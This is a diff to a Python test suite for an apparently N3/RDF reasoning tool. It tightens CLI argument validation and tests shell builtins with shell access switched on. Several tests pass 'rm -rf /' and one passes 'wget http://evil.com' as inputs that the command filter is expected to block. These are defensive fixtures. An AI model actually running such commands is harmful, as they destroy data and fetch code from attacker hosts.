@@ -835,14 +835,14 @@ class TestCLIAdditional:
             os.unlink(fname)
 
     def test_not_entail_triple_invalid_parts(self):
-        """Malformed not-entail-triple doesn't crash CLI."""
+        """Malformed not-entail-triple is an error, not a check that passes."""
         with tempfile.NamedTemporaryFile(mode="w", suffix=".ttl", delete=False) as f:
             f.write("@prefix : <http://ex.org/> .\n:a :p :b .\n")
             fname = f.name
         try:
-            # Only 2 parts — should silently ignore
             r = run_cli("--n3", fname, "--not-entail-triple", "a,b")
-            assert r.returncode == 0
+            assert r.returncode == 1
+            assert "expects 'S,P,O'" in r.stderr
         finally:
             os.unlink(fname)
 
@@ -961,9 +961,8 @@ class TestCLIMain:
     def test_main_not_entail_triple_wrong_format(self, capsys, tmp_path):
         data = tmp_path / "data.ttl"
         data.write_text("@prefix : <http://ex.org/> .\n:a :p :b .\n")
-        # Only 2 parts — silently ignored
         code = self._run_main(["--n3", str(data), "--not-entail-triple", "a,b"])
-        assert code == 0
+        assert code == 1
 
     def test_main_invalid_file_error(self, capsys):
         code = self._run_main(["--n3", "/nonexistent/file.n3"])
@@ -1758,7 +1757,7 @@ class TestLogBuiltins:
 
     def test_log_isBuiltin(self):
         r = log_isBuiltin(
-            [NN("http://www.w3.org/2000/10/swap/math#plus")], None
+            [NN("http://www.w3.org/2000/10/swap/math#plus")], Engine()
         )
         assert r.value == "true"
 
@@ -1871,19 +1870,19 @@ class TestEBuiltins:
         assert isinstance(r, list)
 
     def test_e_exec_safe(self):
-        e = MockEngine()
+        e = Engine(allow_shell=True)
         r = e_exec([L("echo hello")], e)
         assert r is not None
         assert r.value == "0"
 
     def test_e_exec_unsafe_blocked(self):
-        e = MockEngine()
+        e = Engine(allow_shell=True)
         r = e_exec([L("rm -rf /")], e)
         # Unsafe command → rejected (returns -1 as string or similar)
         assert r is not None
 
     def test_e_shell_safe(self):
-        e = MockEngine()
+        e = Engine(allow_shell=True)
         r = e_shell([L("echo hello")], e)
         assert r is not None
         assert "hello" in r.value
@@ -3363,13 +3362,13 @@ class TestEBuiltinsExtended:
 
     def test_e_exec_blocked(self):
         from pyeye.builtins import e_exec
-        r = e_exec([L("rm -rf /")], None)
+        r = e_exec([L("rm -rf /")], Engine(allow_shell=True))
         assert r is not None
         assert r.value == "-1"
 
     def test_e_shell_blocked(self):
         from pyeye.builtins import e_shell
-        r = e_shell([L("wget http://evil.com")], None)
+        r = e_shell([L("wget http://evil.com")], Engine(allow_shell=True))
         assert r is not None
         assert r.value == ""
 
@@ -4162,23 +4161,23 @@ class TestBuiltinsCoverageBoost:
     # --- e_exec/e_shell (safe commands) ---
     def test_e_exec_safe(self):
         from pyeye.builtins import e_exec
-        r = e_exec([L("echo hello")], self.engine)
+        r = e_exec([L("echo hello")], Engine(allow_shell=True))
         assert r is not None
         assert r.value == "0"
 
     def test_e_exec_blocked(self):
         from pyeye.builtins import e_exec
-        r = e_exec([L("rm -rf /")], self.engine)
+        r = e_exec([L("rm -rf /")], Engine(allow_shell=True))
         assert r.value == "-1"
 
     def test_e_shell_safe(self):
         from pyeye.builtins import e_shell
-        r = e_shell([L("echo hello")], self.engine)
+        r = e_shell([L("echo hello")], Engine(allow_shell=True))
         assert r is not None
 
     def test_e_shell_blocked(self):
         from pyeye.builtins import e_shell
-        r = e_shell([L("rm -rf /")], self.engine)
+        r = e_shell([L("rm -rf /")], Engine(allow_shell=True))
         assert r.value == ""
 
     # --- log_ask (SSRF protection) ---
@@ -4200,7 +4199,7 @@ class TestBuiltinsCoverageBoost:
     # --- log_shell ---
     def test_log_shell(self):
         from pyeye.builtins import log_shell
-        r = log_shell([L("echo hi")], self.engine)
+        r = log_shell([L("echo hi")], Engine(allow_shell=True))
         assert r is not None
 
     # --- log_collectAllIn ---
@@ -5891,13 +5890,13 @@ class TestBuiltinsRemainingCoverage:
     def test_safe_run_command_empty(self):
         """Cover _safe_run_command with empty string."""
         from pyeye.builtins import e_exec
-        r = e_exec([L("")], self.engine)
+        r = e_exec([L("")], Engine(allow_shell=True))
         assert r.value == "-1"
 
     def test_safe_run_command_bad_shlex(self):
         """Cover _safe_run_command with bad shlex input."""
         from pyeye.builtins import e_exec
-        r = e_exec([L("echo 'unclosed")], self.engine)
+        r = e_exec([L("echo 'unclosed")], Engine(allow_shell=True))
         assert r.value == "-1"
 
     # --- log_ask unground (line 1208) ---
